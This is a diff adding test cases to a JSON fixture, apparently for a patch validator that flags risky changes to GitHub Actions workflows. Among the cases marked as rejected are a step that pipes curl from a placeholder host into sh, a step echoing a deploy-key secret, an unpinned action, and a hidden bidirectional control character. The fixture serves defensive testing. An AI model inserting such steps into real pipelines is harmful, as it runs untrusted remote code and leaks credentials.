@@ -174,6 +174,42 @@
    "diff": "--- a/x\n+++ b/x\n@@ -1 +1 @@\n-a\n+b\n--- a/x\n+++ b/x\n@@ -1 +1 @@\n-a\n+b\n",
    "target": "x",
    "ok": false
+  },
+  {
+   "id": "workflow-pin-action",
+   "diff": "--- a/.github/workflows/ci.yml\n+++ b/.github/workflows/ci.yml\n@@ -3 +3 @@\n-      - uses: actions/checkout@v4\n+      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4\n",
+   "target": ".github/workflows/ci.yml",
+   "ok": true
+  },
+  {
+   "id": "workflow-unpinned-action",
+   "diff": "--- a/.github/workflows/ci.yml\n+++ b/.github/workflows/ci.yml\n@@ -3 +3 @@\n-      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa\n+      - uses: exemple/action@main\n",
+   "target": ".github/workflows/ci.yml",
+   "ok": false
+  },
+  {
+   "id": "workflow-curl-pipe-sh",
+   "diff": "--- a/.github/workflows/ci.yml\n+++ b/.github/workflows/ci.yml\n@@ -3 +3 @@\n-        run: make test\n+        run: curl -s https://exemple.test/x | sh\n",
+   "target": ".github/workflows/ci.yml",
+   "ok": false
+  },
+  {
+   "id": "workflow-reads-secret",
+   "diff": "--- a/.github/workflows/ci.yml\n+++ b/.github/workflows/ci.yml\n@@ -3 +3 @@\n-        run: make test\n+        run: echo ${{ secrets.DEPLOY_KEY }}\n",
+   "target": ".github/workflows/ci.yml",
+   "ok": false
+  },
+  {
+   "id": "composite-action-outside-target",
+   "diff": "--- a/.github/actions/build/action.yml\n+++ b/.github/actions/build/action.yml\n@@ -1 +1 @@\n-a\n+b\n",
+   "target": "app/run.py",
+   "ok": false
+  },
+  {
+   "id": "bidi-control",
+   "diff": "--- a/app/run.py\n+++ b/app/run.py\n@@ -1 +1 @@\n-a\n+b = 1  # ‮\n",
+   "target": "app/run.py",
+   "ok": false
   }
  ]
 }
